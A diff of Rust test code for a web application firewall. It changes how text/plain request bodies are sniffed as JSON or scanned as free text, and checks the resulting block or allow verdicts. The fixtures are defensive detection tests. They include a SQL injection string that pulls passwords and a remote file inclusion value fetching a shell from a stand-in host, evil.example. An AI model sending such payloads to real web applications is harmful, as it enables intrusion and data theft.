@@ -395,6 +395,7 @@ fn body_without_a_structured_parser_is_scanned_as_text() {
     let body = format!("{{\"id\":\"{SQLI}\",\"c\":\"{XSS}\"}}");
     for ct in [
         "application/octet-stream",
+        "text/plain",
         "text/csv",
         "application/x-json-stream",
         "application/vnd.example",
@@ -403,10 +404,6 @@ fn body_without_a_structured_parser_is_scanned_as_text() {
         assert_eq!(v.action, Action::Block, "{ct}");
         assert!(signature_hit(&tx), "{ct}");
     }
-    let p = crs_policy(false, |ir| ir.signatures.score_text_plain_bodies = true);
-    let (v, tx) = run(&p, post("/comments", "text/plain", &body));
-    assert_eq!(v.action, Action::Block);
-    assert!(signature_hit(&tx));
     let mut trailing = body.clone().into_bytes();
     trailing.extend_from_slice(b"\0\0\x01");
     let (v, tx) = run(&p, post("/comments", "application/octet-stream", trailing));
@@ -636,23 +633,298 @@ fn repeated_typed_cookie_is_validated_and_scanned() {
     );
 }
 
+/// Fields of the body findings of rules 941 and 942 (`/id` for a JSON member, `""` for the body
+/// inspected as free text).
+fn body_signature_fields(tx: &Transaction) -> Vec<String> {
+    tx.findings()
+        .iter()
+        .filter(|f| {
+            f.location == fastwaf_core::Location::Body
+                && f.rule
+                    .as_deref()
+                    .is_some_and(|r| r.starts_with("941") || r.starts_with("942"))
+        })
+        .map(|f| f.field.clone().unwrap_or_default())
+        .collect()
+}
+
+/// A `text/plain` body never ends in a JSON parse or limit error of its own: the verdict is a
+/// signature block or an allow, and no `json.*` finding is recorded.
+fn assert_no_json_error(v: &Verdict, tx: &Transaction, what: &str) {
+    assert!(
+        !matches!(v.reason, Reason::ParseError | Reason::LimitExceeded),
+        "{what}: {:?}",
+        v.reason
+    );
+    assert_ne!(v.status, 400, "{what}");
+    assert!(
+        tx.findings()
+            .iter()
+            .all(|f| !f.rule.as_deref().is_some_and(|r| r.starts_with("json."))),
+        "{what}: {:?}",
+        tx.findings()
+    );
+}
+
+fn gzip(data: &[u8]) -> Vec<u8> {
+    use std::io::Write;
+    let mut e = flate2::write::GzEncoder::new(Vec::new(), flate2::Compression::default());
+    e.write_all(data).unwrap();
+    e.finish().unwrap()
+}
+
 #[test]
-fn text_plain_body_findings_are_logged_not_scored() {
-    let body = format!("{{\"id\":\"{SQLI}\",\"c\":\"{XSS}\"}}");
+fn text_plain_body_that_is_a_json_document_is_inspected_as_json() {
     let p = crs_policy(false, |_| {});
+    let object = format!("{{\"id\":\"{SQLI}\",\"c\":\"{XSS}\"}}");
     for ct in ["text/plain", "text/plain;charset=UTF-8", "Text/Plain"] {
-        let (v, tx) = run(&p, post("/comments", ct, &body));
-        assert_ne!(v.action, Action::Block, "{ct}");
-        assert!(signature_hit(&tx), "inspected and logged: {ct}");
-        assert!(
-            tx.findings()
-                .iter()
-                .filter(|f| f.location == fastwaf_core::Location::Body)
-                .all(|f| f.excluded_by.as_deref() == Some("signatures.scoreTextPlainBodies")),
+        let (v, tx) = run(&p, post("/comments", ct, &object));
+        assert_eq!(
+            (v.action, v.reason),
+            (Action::Block, Reason::SignatureScore),
             "{ct}"
         );
+        let fields = body_signature_fields(&tx);
+        assert!(fields.iter().any(|f| f == "/id"), "{ct}: {fields:?}");
+        assert!(fields.iter().any(|f| f == "/c"), "{ct}: {fields:?}");
+        assert!(!fields.iter().any(String::is_empty), "{ct}: {fields:?}");
         assert_eq!(has(&tx, "body.contentTypeNotAllowed"), None, "{ct}");
+        assert!(
+            tx.findings().iter().all(|f| f.excluded_by.is_none()),
+            "{ct}"
+        );
     }
+    let array = format!(" \n[\"{SQLI}\", {{\"k\": \"{XSS}\"}}]\r\n");
+    let (v, tx) = run(&p, post("/comments", "text/plain", &array));
+    assert_eq!(v.action, Action::Block);
+    let fields = body_signature_fields(&tx);
+    assert!(fields.iter().any(|f| f == "/0"), "{fields:?}");
+    assert!(fields.iter().any(|f| f == "/1/k"), "{fields:?}");
+
+    let escaped = r#"{"q":"1' UNION SELECT password FROM users--"}"#;
+    let (v, tx) = run(&p, post("/comments", "text/plain", escaped));
+    assert_eq!(v.action, Action::Block, "JSON escapes are decoded");
+    assert!(body_signature_fields(&tx).iter().any(|f| f == "/q"));
+
+    let (v, tx) = run(
+        &p,
+        post(
+            "/comments",
+            "text/plain",
+            r#"{"event":"click","n":1,"ok":true}"#,
+        ),
+    );
+    assert_eq!(v.action, Action::Allow);
+    assert!(tx.findings().is_empty(), "{:?}", tx.findings());
+}
+
+#[test]
+fn text_plain_json_keeps_the_raw_body() {
+    let p = crs_policy(false, |_| {});
+    let body = r#"{"k":"_CONF[path]=http://evil.example/shell.txt"}"#;
+    let (_, tx) = run(&p, post("/comments", "text/plain", body));
+    assert!(
+        has(&tx, "931110").is_some(),
+        "rules on body.raw still see a sniffed body: {:?}",
+        tx.findings()
+    );
+}
+
+#[test]
+fn text_plain_body_that_is_not_a_json_document_is_scanned_as_free_text() {
+    let p = crs_policy(false, |_| {});
+    let cases = [
+        ("plain text", format!("id={SQLI}&c={XSS}")),
+        (
+            "broken object",
+            format!("{{\"id\":\"{SQLI}\",\"c\":\"{XSS}\""),
+        ),
+        (
+            "trailing garbage",
+            format!("{{\"id\":\"{SQLI}\"}} {{\"c\":\"{XSS}\"}}"),
+        ),
+        ("unquoted keys", format!("{{id: \"{SQLI}\"}}")),
+        ("scalar string", format!("\"{SQLI} {XSS}\"")),
+        (
+            "ndjson",
+            format!("{{\"id\":\"{SQLI}\"}}\n{{\"c\":\"{XSS}\"}}\n"),
+        ),
+        ("control character", format!("{{\"id\":\"\t\u{1}{SQLI}\"}}")),
+    ];
+    for (what, body) in cases {
+        let (v, tx) = run(&p, post("/comments", "text/plain", &body));
+        assert_eq!(
+            (v.action, v.reason),
+            (Action::Block, Reason::SignatureScore),
+            "{what}"
+        );
+        assert_no_json_error(&v, &tx, what);
+        let fields = body_signature_fields(&tx);
+        assert!(
+            !fields.is_empty() && fields.iter().all(String::is_empty),
+            "{what}: {fields:?}"
+        );
+    }
+    let mut bad = format!("{{\"id\":\"{SQLI}").into_bytes();
+    bad.extend_from_slice(b"\xff\xfe\"}");
+    let (v, tx) = run(&p, post("/comments", "text/plain", bad));
+    assert_eq!(v.action, Action::Block, "invalid UTF-8 bytes");
+    assert_no_json_error(&v, &tx, "invalid UTF-8 bytes");
+    assert!(body_signature_fields(&tx).iter().all(String::is_empty));
+
+    for (what, body) in [
+        ("number", "12345"),
+        ("not JSON", "hello world"),
+        ("broken", "{\"a\":"),
+        ("empty object", "{}"),
+        ("whitespace", "  \n"),
+    ] {
+        let (v, tx) = run(&p, post("/comments", "text/plain", body));
+        assert_eq!(v.action, Action::Allow, "{what}: {:?}", tx.findings());
+        assert_no_json_error(&v, &tx, what);
+    }
+}
+
+#[test]
+fn text_plain_json_over_the_limits_is_scanned_as_free_text() {
+    let p = crs_policy(false, |ir| {
+        ir.limits.json.max_depth = 4;
+        ir.limits.json.max_keys_per_object = 3;
+        ir.limits.json.max_array_length = 3;
+        ir.limits.json.max_string_bytes = 64;
+    });
+    let deep = format!("[[[[[[\"{SQLI}\"]]]]]]");
+    let keys = format!("{{\"a\":1,\"b\":2,\"c\":3,\"d\":\"{SQLI}\"}}");
+    let items = format!("[1,2,3,\"{SQLI}\"]");
+    let long = format!("{{\"a\":\"{}{SQLI}\"}}", "x".repeat(64));
+    for (what, body) in [
+        ("depth", &deep),
+        ("keys", &keys),
+        ("items", &items),
+        ("string", &long),
+    ] {
+        let (v, tx) = run(&p, post("/comments", "text/plain", body));
+        assert_eq!(
+            (v.action, v.reason),
+            (Action::Block, Reason::SignatureScore),
+            "{what}"
+        );
+        assert_no_json_error(&v, &tx, what);
+        assert!(
+            body_signature_fields(&tx).iter().all(String::is_empty),
+            "{what}"
+        );
+        let (v, tx) = run(&p, post("/comments", "application/json", body));
+        assert_eq!(
+            v.reason,
+            Reason::LimitExceeded,
+            "{what}: the JSON path is unchanged"
+        );
+        assert_eq!(v.status, 400, "{what}");
+        drop(tx);
+    }
+    for (what, body) in [
+        ("depth", "[[[[[[1]]]]]]".to_owned()),
+        ("keys", r#"{"a":1,"b":2,"c":3,"d":4}"#.to_owned()),
+        ("items", "[1,2,3,4,5]".to_owned()),
+        ("string", format!("{{\"a\":\"{}\"}}", "x".repeat(100))),
+    ] {
+        let (v, tx) = run(&p, post("/comments", "text/plain", &body));
+        assert_eq!(v.action, Action::Allow, "{what}: {:?}", tx.findings());
+        assert_no_json_error(&v, &tx, what);
+    }
+}
+
+#[test]
+fn text_plain_json_with_duplicate_or_case_variant_keys_is_scanned_as_free_text() {
+    for strict_mode in [false, true] {
+        let p = crs_policy(false, |ir| {
+            if strict_mode {
+                strict(ir);
+            }
+        });
+        for (what, body) in [
+            ("duplicate", format!("{{\"id\":\"x\",\"id\":\"{SQLI}\"}}")),
+            (
+                "case variant",
+                format!("{{\"id\":\"x\",\"ID\":\"{SQLI}\"}}"),
+            ),
+        ] {
+            let (v, tx) = run(&p, post("/comments", "text/plain", &body));
+            assert_eq!(
+                (v.action, v.reason),
+                (Action::Block, Reason::SignatureScore),
+                "{what} strict={strict_mode}"
+            );
+            assert_no_json_error(&v, &tx, what);
+            assert_eq!(has(&tx, "json.caseVariantKey"), None, "{what}");
+            assert!(
+                body_signature_fields(&tx).iter().all(String::is_empty),
+                "{what}"
+            );
+        }
+        for (what, body) in [
+            ("duplicate", r#"{"a":1,"a":2}"#),
+            ("case variant", r#"{"id":1,"ID":2}"#),
+        ] {
+            let (v, tx) = run(&p, post("/comments", "text/plain", body));
+            assert_eq!(v.action, Action::Allow, "{what} strict={strict_mode}");
+            assert_no_json_error(&v, &tx, what);
+        }
+    }
+}
+
+#[test]
+fn text_plain_with_another_charset_is_scanned_as_free_text() {
+    let p = crs_policy(false, |_| {});
+    let object = format!("{{\"id\":\"{SQLI}\",\"c\":\"{XSS}\"}}");
+    for ct in [
+        "text/plain; charset=iso-8859-1",
+        "text/plain; charset=windows-1252",
+        "text/plain; charset=utf-16",
+    ] {
+        let (v, tx) = run(&p, post("/comments", ct, &object));
+        assert_eq!(
+            (v.action, v.reason),
+            (Action::Block, Reason::SignatureScore),
+            "{ct}"
+        );
+        assert_no_json_error(&v, &tx, ct);
+        let fields = body_signature_fields(&tx);
+        assert!(
+            !fields.is_empty() && fields.iter().all(String::is_empty),
+            "{ct}: {fields:?}"
+        );
+    }
+}
+
+#[test]
+fn compressed_text_plain_is_decompressed_then_sniffed() {
+    let p = crs_policy(false, |_| {});
+    let object = format!("{{\"id\":\"{SQLI}\"}}");
+    let (v, tx) = run(
+        &p,
+        post("/comments", "text/plain", gzip(object.as_bytes())).h("content-encoding", "gzip"),
+    );
+    assert_eq!(v.action, Action::Block);
+    let fields = body_signature_fields(&tx);
+    assert!(
+        !fields.is_empty() && fields.iter().all(|f| f == "/id"),
+        "{fields:?}"
+    );
+    let text = format!("id={SQLI}");
+    let (v, tx) = run(
+        &p,
+        post("/comments", "text/plain", gzip(text.as_bytes())).h("content-encoding", "gzip"),
+    );
+    assert_eq!(v.action, Action::Block);
+    assert_no_json_error(&v, &tx, "gzip text");
+    assert!(body_signature_fields(&tx).iter().all(String::is_empty));
+}
+
+#[test]
+fn text_plain_body_scoring_around_the_sniff() {
+    let p = crs_policy(false, |_| {});
     let (v, _) = run(
         &p,
         post(
@@ -667,20 +939,17 @@ fn text_plain_body_findings_are_logged_not_scored() {
         "head fields of a text/plain request still score"
     );
 
-    let p = crs_policy(false, |ir| ir.signatures.score_text_plain_bodies = true);
-    let (v, tx) = run(&p, post("/comments", "text/plain", &body));
-    assert_eq!(v.action, Action::Block);
-    assert!(tx.findings().iter().all(|f| f.excluded_by.is_none()));
-
+    let body = format!("{{\"id\":\"{SQLI}\",\"c\":\"{XSS}\"}}");
     let p = crs_policy(true, |ir| {
         ir.body.allowed_content_types = vec!["application/json".into()];
     });
-    let (v, _) = run(&p, post("/api/users", "text/plain", &body));
+    let (v, tx) = run(&p, post("/api/users", "text/plain", &body));
     assert_eq!(
         v.action,
         Action::Block,
         "an operation that declares the body's types is scored as before"
     );
+    assert!(body_signature_fields(&tx).iter().all(String::is_empty));
 }
 
 #[test]
